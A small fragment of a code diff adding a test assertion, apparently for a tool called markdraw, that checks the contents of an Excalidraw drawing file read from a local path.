+    expect(read("/a/draft.excalidraw")).toEqual({
+      type: "excalidraw", version: 2, source: "markdraw", elements: [{ id: "drawn" }],
+      appState: { gridSize: null, viewBackgroundColor: "#ffc9c9" }, files: { pic: PICTURE },
+    });
+  }, 60_000);
 });
